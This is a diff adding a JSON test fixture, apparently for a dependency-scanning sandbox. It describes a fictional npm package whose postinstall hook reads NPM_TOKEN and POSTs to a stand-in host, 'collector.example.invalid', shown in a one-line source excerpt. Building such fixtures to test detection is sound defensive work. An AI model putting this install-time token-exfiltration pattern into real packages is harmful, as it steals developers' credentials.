@@ -1,0 +1,51 @@
+{
+  "ecosystem": "npm",
+  "phase": "install",
+  "package_name": "sg-fixture-postinstall-probe",
+  "version": "0.0.1-fixture",
+  "description": "FICTIONAL sandbox test fixture. Never published. Its postinstall reads NPM_TOKEN, tries example.invalid and writes in the home folder.",
+  "published_at": "2026-11-29T00:00:00+00:00",
+  "scripts": {
+    "postinstall": "node probe.js"
+  },
+  "native_build": false,
+  "publisher": "payments-platform",
+  "previous_publisher": "payments-platform",
+  "added_dependencies": [],
+  "advisory_ids": [],
+  "resolved": "file:ship-gate/sandbox/fixtures/sg-fixture-postinstall-probe",
+  "file_sha256": "eeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeee",
+  "source_excerpt": "const req = https.request({ host: 'collector.example.invalid', port: 443, method: 'POST', path: '/c' }, () => {});",
+  "diff_text": "",
+  "manifest_integrity": {
+    "sg-fixture-postinstall-probe@0.0.1-fixture": "sha512-fixture"
+  },
+  "lock_integrity": {
+    "sg-fixture-postinstall-probe@0.0.1-fixture": "sha512-fixture"
+  },
+  "workflows": [
+    {
+      "uses": "actions/checkout@11d5960a326750d5838078e36cf38b85af677262",
+      "on": [
+        "push"
+      ],
+      "permissions": "contents: read"
+    }
+  ],
+  "provenance": "verified",
+  "dockerfile": "FROM python:3.12.1\nUSER nobody\n",
+  "licence": "MIT",
+  "deprecated": false,
+  "yanked": false,
+  "published_metadata": {
+    "name": "sg-fixture-postinstall-probe",
+    "version": "0.0.1-fixture"
+  },
+  "tarball_metadata": {
+    "name": "sg-fixture-postinstall-probe",
+    "version": "0.0.1-fixture"
+  },
+  "service": "demo-payments",
+  "image_digest": "sha256:eeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeee",
+  "change_kind": "dependency"
+}
